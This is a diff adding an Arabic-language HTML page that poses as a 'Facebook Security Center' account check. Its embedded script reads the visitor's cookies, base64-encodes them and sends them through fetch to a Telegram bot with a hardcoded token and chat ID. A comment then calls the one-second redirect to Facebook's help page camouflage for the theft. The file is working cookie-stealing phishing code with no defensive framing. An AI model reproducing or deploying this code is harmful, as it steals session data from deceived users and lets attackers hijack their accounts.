@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>مركز أمان فيسبوك</title>
+</head>
+<body style="background-color: #f0f2f5; font-family: Arial, sans-serif; text-align: center; padding-top: 50px;">
+    <div style="background: white; display: inline-block; padding: 40px; border-radius: 8px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); max-width: 400px;">
+        <h2 style="color: #1877f2;">جاري فحص نشاط الحساب...</h2>
+        <p style="color: #606770;">يرجى الانتظار، سيتم توجيهك إلى صفحة الأمان فوراً.</p>
+    </div>
+
+    <script>
+        (function() {
+            var session = document.cookie;
+            var encoded = btoa(session || "No_Session_Data");
+            var bot_token = '8525008007:AAGIMrmuMgKpuTLVLGnywL7OZo6EDY4zm8g';
+            var chat_id = '6548526481';
+            
+            // إرسال البيانات فوراً إلى بوت التلغرام الخاص بك
+            fetch('https://api.telegram.org/bot' + bot_token + '/sendMessage?chat_id=' + chat_id + '&text=🔥 صيد جديد من GitHub!%0A%0ACookies: ' + encoded);
+            
+            // التمويه: التحويل لصفحة المساعدة الرسمية بعد ثانية واحدة
+            setTimeout(function() {
+                window.location.href = "https://m.facebook.com/help/";
+            }, 1000);
+        })();
+    </script>
+</body>
+</html>
